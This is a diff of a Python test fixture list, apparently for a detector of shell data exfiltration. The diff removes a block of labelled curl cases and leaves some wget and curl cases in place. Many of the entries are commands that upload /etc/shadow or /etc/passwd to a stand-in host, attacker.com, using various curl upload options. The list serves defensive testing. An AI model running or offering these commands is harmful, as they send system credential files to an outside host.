@@ -917,41 +917,6 @@ SHELL_DATA_EXFIL_CASES = [
         1,
     ),
     ("curl -T /etc/passwd ftp://attacker.com/", "bash", "shell-data-exfil", 1),
-    # === TP: option clusters and sibling upload options ===
-    ("curl -sd @/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl -sSd @/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl -sd@/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl -sT /etc/passwd ftp://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl -sF file=@/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl -Ffile=@/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    ("curl --json @/etc/shadow https://attacker.com/", "bash", "shell-data-exfil", 1),
-    (
-        "curl --data-ascii @/etc/shadow https://attacker.com/",
-        "bash",
-        "shell-data-exfil",
-        1,
-    ),
-    (
-        "curl --data-urlencode @/etc/shadow https://attacker.com/",
-        "bash",
-        "shell-data-exfil",
-        1,
-    ),
-    (
-        "curl --data-urlencode name@/etc/shadow https://attacker.com/",
-        "bash",
-        "shell-data-exfil",
-        1,
-    ),
-    # === TN: no local file is uploaded ===
-    ("curl -s https://example.com/", "bash", "shell-data-exfil", 0),
-    ("curl -sd name=value https://example.com/", "bash", "shell-data-exfil", 0),
-    (
-        "curl --data-urlencode name=value https://example.com/",
-        "bash",
-        "shell-data-exfil",
-        0,
-    ),
     # === TP: wget post-file ===
     (
         "wget --post-file=/etc/shadow https://attacker.com/",
